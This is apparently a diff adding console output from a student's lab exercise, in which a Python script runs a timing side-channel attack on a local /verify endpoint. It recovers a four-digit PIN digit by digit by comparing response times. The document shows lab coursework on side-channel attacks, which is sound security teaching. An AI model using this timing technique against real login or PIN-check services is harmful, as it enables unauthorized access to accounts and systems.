@@ -1,0 +1,70 @@
+PS E:\4-1\4-1 our LABS\406\OFF2Try1\TRY1> python .\2105047.py
+============================================================
+ Starting Timing Attack Exploit against http://127.0.0.1:5000/verify
+ Target Student ID : 047
+ Samples per guess : 5
+============================================================
+
+[*] Recovering digit at position 1 of 4 ...
+    tried 0000 ->  16.455 ms
+    tried 1000 ->  15.609 ms
+    tried 2000 ->  10.237 ms
+    tried 3000 ->   7.930 ms
+    tried 4000 ->   8.656 ms
+    tried 5000 ->  16.900 ms
+    tried 6000 ->  12.514 ms
+    tried 7000 ->  15.896 ms
+    tried 8000 ->  15.759 ms
+    tried 9000 ->  30.256 ms
+    [saved chart] Plots\position_1.png
+[+] Found digit '9' -> pin so far: 9
+
+[*] Recovering digit at position 2 of 4 ...
+    tried 9000 ->  32.505 ms
+    tried 9100 ->  30.807 ms
+    tried 9200 ->  46.898 ms
+    tried 9300 ->  30.819 ms
+    tried 9400 ->  31.112 ms
+    tried 9500 ->  31.285 ms
+    tried 9600 ->  29.096 ms
+    tried 9700 ->  30.521 ms
+    tried 9800 ->  31.169 ms
+    tried 9900 ->  31.193 ms
+    [saved chart] Plots\position_2.png
+[+] Found digit '2' -> pin so far: 92
+
+[*] Recovering digit at position 3 of 4 ...
+    tried 9200 ->  49.054 ms
+    tried 9210 ->  46.799 ms
+    tried 9220 ->  46.648 ms
+    tried 9230 ->  46.929 ms
+    tried 9240 ->  46.503 ms
+    tried 9250 ->  46.936 ms
+    tried 9260 ->  61.716 ms
+    tried 9270 ->  47.286 ms
+    tried 9280 ->  46.250 ms
+    tried 9290 ->  46.737 ms
+    [saved chart] Plots\position_3.png
+[+] Found digit '6' -> pin so far: 926
+
+[*] Recovering digit at position 4 of 4 ...
+    tried 9260 ->  63.016 ms
+    tried 9261 ->  62.339 ms
+    tried 9262 ->  62.134 ms
+    tried 9263 ->  62.311 ms
+    tried 9264 ->  62.434 ms
+    tried 9265 ->  77.763 ms
+    tried 9266 ->  62.532 ms
+    tried 9267 ->  61.941 ms
+    tried 9268 ->  64.740 ms
+    tried 9269 ->  62.521 ms
+    [saved chart] Plots\position_4.png
+[+] Found digit '5' -> pin so far: 9265
+
+[+] Server replied 200 OK, the whole PIN is correct. Stopping the search early.
+
+[*] Verifying recovered PIN with server...
+
+============================================================
+[+] VERIFIED! Recovered PIN: 9265
+============================================================
